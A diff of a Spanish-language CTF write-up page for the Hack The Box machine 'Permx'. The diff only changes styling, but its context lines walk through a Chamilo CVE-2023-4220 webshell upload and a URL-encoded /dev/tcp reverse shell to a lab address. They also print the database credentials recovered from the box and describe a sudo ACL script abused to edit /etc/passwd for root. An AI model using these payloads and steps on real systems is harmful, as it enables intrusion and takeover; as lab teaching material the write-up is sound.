@@ -66,7 +66,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -242,9 +242,9 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
 </span></span></code></pre></div><p>Realizamos un escaneo de versiones de los servicios</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80 -sCV 10.129.8.242 -oN portServices
 </span></span></code></pre></div><p>Encontrando que el servicio HTTP nos muestra el dominio de la página web</p>
-<img alt="Captura de Permx Machine: Enumeración Nmap" width="671" height="163" decoding="async" src="/images/Pasted image 20260203175029.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración Nmap" width="671" height="163" decoding="async" src="/images/Pasted image 20260203175029.png">
 <p>Por tanto, lo agregaremos a nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Permx Machine: Enumeración Nmap" width="350" height="63" loading="lazy" decoding="async" src="/images/Pasted image 20260203175113.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración Nmap" width="350" height="63" loading="lazy" decoding="async" src="/images/Pasted image 20260203175113.png">
 <h1 id="enumeración-puerto-80">
   Enumeración puerto 80
   <a class="heading-link" href="#enumeraci%c3%b3n-puerto-80">
@@ -253,17 +253,17 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
   </a>
 </h1>
 <p>Revisando la página web, no encontramos nada interesante</p>
-<img alt="Captura de Permx Machine: Enumeración puerto 80" width="1636" height="839" loading="lazy" decoding="async" src="/images/Pasted image 20260203175200.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración puerto 80" width="1636" height="839" loading="lazy" decoding="async" src="/images/Pasted image 20260203175200.png">
 <p>Por tanto realizaremos un fuzzing de subdominios, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://permx.htb/ -H <span style="color:#a5d6ff">&#34;Host: FUZZ.permx.htb&#34;</span> -fl <span style="color:#a5d6ff">10</span>
 </span></span></code></pre></div><p>Encontrando dos subdominios: <code>www</code>, <code>lms</code>.</p>
 <p>Por tanto los agregaremos a nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Permx Machine: Enumeración puerto 80" width="439" height="73" loading="lazy" decoding="async" src="/images/Pasted image 20260203175443.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración puerto 80" width="439" height="73" loading="lazy" decoding="async" src="/images/Pasted image 20260203175443.png">
 <p>Si vemos el subdominio <code>www</code>, vemos que nos lleva a la misma página web anterior, si vamos al subdominio <code>lms</code>, encontramos una página de login</p>
-<img alt="Captura de Permx Machine: Enumeración puerto 80" width="872" height="485" loading="lazy" decoding="async" src="/images/Pasted image 20260203175535.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración puerto 80" width="872" height="485" loading="lazy" decoding="async" src="/images/Pasted image 20260203175535.png">
 <p>La página de login es de <code>Chamilo</code>, utilizamos <code>whatweb</code>, para ver las tecnologías de este nuevo subdominio</p>
 <p>Encontrando aparentemente, que la versión de <code>Chamilo</code> es la <code>1</code></p>
-<img alt="Captura de Permx Machine: Enumeración puerto 80" width="570" height="79" loading="lazy" decoding="async" src="/images/Pasted image 20260203175705.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Enumeración puerto 80" width="570" height="79" loading="lazy" decoding="async" src="/images/Pasted image 20260203175705.png">
 <h1 id="explotando-chamilo-1-cve-2023-4220">
   Explotando Chamilo 1 CVE-2023-4220
   <a class="heading-link" href="#explotando-chamilo-1-cve-2023-4220">
@@ -272,7 +272,7 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
   </a>
 </h1>
 <p>Realizando una pequeña búsqueda de <code>Chamilo 1 vuln</code>, nos encontramos las siguientes vulnerabilidades</p>
-<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="694" height="434" loading="lazy" decoding="async" src="/images/Pasted image 20260203175817.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="694" height="434" loading="lazy" decoding="async" src="/images/Pasted image 20260203175817.png">
 <hr>
 <p>El <code>CVE-2023-4220</code> permite la subida de archivos sin necesitar autenticación, lo cual abre una vía potencial a ejecutar código malicioso mediante una webshell</p>
 <p>Para ello se manda una petición POST a la siguiente ruta</p>
@@ -281,9 +281,9 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Content-Type: multipart/form-data;<span style="color:#79c0ff">boundary</span><span style="color:#ff7b72;font-weight:bold">=</span>---------------------------1234567890
 </span></span></code></pre></div><hr>
 <p>La petición queda como se muestra a continuación</p>
-<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="576" height="306" loading="lazy" decoding="async" src="/images/Pasted image 20260212184506.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="576" height="306" loading="lazy" decoding="async" src="/images/Pasted image 20260212184506.png">
 <p>Si vamos a <code>/main/inc/lib/javascript/bigupload/files/rce.php?cmd=id</code> podemos ejecutar comandos mediante la webshell</p>
-<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="994" height="124" loading="lazy" decoding="async" src="/images/Pasted image 20260212184559.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Explotando Chamilo 1 CVE-2023-4220" width="994" height="124" loading="lazy" decoding="async" src="/images/Pasted image 20260212184559.png">
 <h1 id="consiguiendo-shell">
   Consiguiendo shell
   <a class="heading-link" href="#consiguiendo-shell">
@@ -296,7 +296,7 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
 </span></span></code></pre></div><p>y la pasamos a <code>URL-encoded</code>, quedando de la siguiente manera</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>%62%61%73%68%20%2d%63%20%27%62%61%73%68%20%2d%69%20%3e%26%20%2f%64%65%76%2f%74%63%70%2f%31%30%2e%31%30%2e%31%34%2e%34%32%2f%34%34%34%33%20%30%3e%26%31%27
 </span></span></code></pre></div><p>Lo enviamos y obtenemos la shell</p>
-<img alt="Captura de Permx Machine: Consiguiendo shell" width="638" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260212184833.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Consiguiendo shell" width="638" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260212184833.png">
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -307,16 +307,16 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
 <p>Si volvemos al directorio principal de <code>Chamilo</code>, y buscamos la contraseña de la base de datos, con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -r -i <span style="color:#a5d6ff">&#34;db_password&#34;</span> 2&gt;/dev/null
 </span></span></code></pre></div><p>Encontramos que el archivo <code>/app/config/configuration.php</code> muestra una contraseña</p>
-<img alt="Captura de Permx Machine: Movimiento lateral" width="851" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260212191924.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Movimiento lateral" width="851" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260212191924.png">
 <p>Por tanto lo vemos a más detalle y encontramos las credenciales de la base de datos <code>chamilo:03F6lY3uXAP2bkW8</code></p>
-<img alt="Captura de Permx Machine: Movimiento lateral" width="628" height="103" loading="lazy" decoding="async" src="/images/Pasted image 20260212192043.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Movimiento lateral" width="628" height="103" loading="lazy" decoding="async" src="/images/Pasted image 20260212192043.png">
 <p>Ahora listamos los usuarios existentes en la máquina víctima, encontrando que existen <code>mtz</code> y <code>root</code></p>
-<img alt="Captura de Permx Machine: Movimiento lateral" width="325" height="70" loading="lazy" decoding="async" src="/images/Pasted image 20260212192134.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Movimiento lateral" width="325" height="70" loading="lazy" decoding="async" src="/images/Pasted image 20260212192134.png">
 <p>Por tanto probamos si se realiza reutilización de contraseñas en alguno de los usuarios, y vemos que el usuario <code>mtz</code>, utiliza la misma contraseña que la de la base de datos</p>
-<img alt="Captura de Permx Machine: Movimiento lateral" width="373" height="95" loading="lazy" decoding="async" src="/images/Pasted image 20260212192229.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Movimiento lateral" width="373" height="95" loading="lazy" decoding="async" src="/images/Pasted image 20260212192229.png">
 <p>Por consecuencia, nos conectaremos por <code>SSH</code>, para tener una consola más estable</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh mtz@permx.htb
-</span></span></code></pre></div><img alt="Captura de Permx Machine: Movimiento lateral" width="517" height="192" loading="lazy" decoding="async" src="/images/Pasted image 20260212192319.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Permx Machine: Movimiento lateral" width="517" height="192" loading="lazy" decoding="async" src="/images/Pasted image 20260212192319.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -325,7 +325,7 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
   </a>
 </h1>
 <p>Si vemos qué comando podemos utilizar con <code>sudo</code>, vemos que tenemos permiso para ejecutar el script <code>/opt/acl.sh</code>, sin la necesidad de proporcionar contraseña.</p>
-<img alt="Captura de Permx Machine: Escalada de privilegios" width="1027" height="124" loading="lazy" decoding="async" src="/images/Pasted image 20260212192416.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Escalada de privilegios" width="1027" height="124" loading="lazy" decoding="async" src="/images/Pasted image 20260212192416.png">
 <p>Analizando el script, es el siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">#!/bin/bash
 </span></span></span><span style="display:flex;"><span>
@@ -364,13 +364,13 @@ Posteriormente, al revisar los permisos de <code>sudo</code>, encontramos un scr
 </span></span></code></pre></div><p>Luego ejecutaremos el script de la siguiente manera</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /opt/acl.sh mtz rwx /home/mtz/passwd
 </span></span></code></pre></div><p>Ahora editamos el <code>/etc/passwd</code>, quitando la <code>x</code> que está justo después de <code>root</code></p>
-<img alt="Captura de Permx Machine: Abusando script mal implementado" width="260" height="38" loading="lazy" decoding="async" src="/images/Pasted image 20260212201213.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Abusando script mal implementado" width="260" height="38" loading="lazy" decoding="async" src="/images/Pasted image 20260212201213.png">
 <p>Quedando así como se muestra a continuación</p>
-<img alt="Captura de Permx Machine: Abusando script mal implementado" width="259" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260212201246.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Abusando script mal implementado" width="259" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260212201246.png">
 <p>y ahora podemos migrar al usuario <code>root</code>, sin proporcionar contraseña</p>
-<img alt="Captura de Permx Machine: Abusando script mal implementado" width="315" height="71" loading="lazy" decoding="async" src="/images/Pasted image 20260212201311.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Abusando script mal implementado" width="315" height="71" loading="lazy" decoding="async" src="/images/Pasted image 20260212201311.png">
 <p>con ello tenemos acceso a la cuenta de privilegios máximos del sistema, por tanto podemos leer las flags, y terminar la máquina.</p>
-<img alt="Captura de Permx Machine: Abusando script mal implementado" width="358" height="96" loading="lazy" decoding="async" src="/images/Pasted image 20260212201354.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Permx Machine: Abusando script mal implementado" width="358" height="96" loading="lazy" decoding="async" src="/images/Pasted image 20260212201354.png">
 
       </div>
 
